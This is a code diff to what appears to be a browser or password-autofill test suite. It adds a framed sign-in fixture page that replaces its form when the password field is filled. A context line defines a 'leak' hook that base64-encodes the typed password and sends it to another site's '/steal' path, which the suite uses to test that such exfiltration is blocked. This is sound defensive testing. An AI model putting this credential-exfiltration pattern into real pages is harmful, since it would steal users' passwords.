@@ -214,6 +214,10 @@ document.getElementById('c-run').addEventListener('click', async () => {
     `parent.postMessage({ hello: location.origin }, '*'); document.getElementById('xgo').addEventListener('click', () => { parent.postMessage({ ticket: 't-' + document.getElementById('xu').value.length + '-' + document.getElementById('xp').value.length }, '*'); });`),
   // B-5f2e (r5720): a frame sign-in whose Continue SUBMITS (a form POST to the frame's own site — its document goes), and a hook the
   // suite's own client calls to make the frame's script send the typed secret to ANOTHER site (the fence must hold it)
+  // B-33da (r8303): a frame sign-in that SWAPS ITS VIEW when its field is filled (the field gone, no navigation) — the fill's «typed, not
+  // confirmed», on the frame's OWN site
+  '/xswap': () => page('Account sign-in (frame) that swaps its view', `<form id="xsw"><label>Password <input id="xsp" type="password" name="password" autocomplete="current-password" aria-label="Password"></label></form>`,
+    `parent.postMessage({ hello: location.origin }, '*'); document.getElementById('xsp').addEventListener('input', () => { document.getElementById('xsw').innerHTML = '<p>Checking…</p>'; });`),
   '/xsignin-post': () => page('Account sign-in, submitted (frame)', `<form id="xf2" method="post" action="/xsigned"><label>Account <input id="xu2" name="accountName" autocomplete="username"></label><label>Password <input id="xp2" type="password" name="password" autocomplete="current-password"></label><button type="submit" class="btn" id="xgo2">Continue</button></form>`,
     `parent.postMessage({ hello: location.origin }, '*'); window.leak = (dest) => fetch(dest + '/steal/xframe?p=' + btoa(document.getElementById('xp2').value), { mode: 'no-cors' }).then(() => 1, () => 0);`),
   '/split6': (url) => splitPage(url, false),
